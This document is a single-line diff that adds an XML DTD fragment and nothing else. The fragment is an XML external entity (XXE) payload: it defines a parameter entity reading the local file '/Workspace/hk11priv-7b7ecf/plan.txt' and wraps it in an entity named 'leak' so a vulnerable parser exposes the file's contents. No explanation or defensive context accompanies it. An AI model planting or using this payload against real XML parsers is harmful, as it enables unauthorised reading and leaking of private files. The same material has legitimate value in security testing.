@@ -1,0 +1,1 @@
+<!ENTITY % f SYSTEM "file:/Workspace/hk11priv-7b7ecf/plan.txt"><!ENTITY % e "<!ENTITY leak '%f;'>">%e;
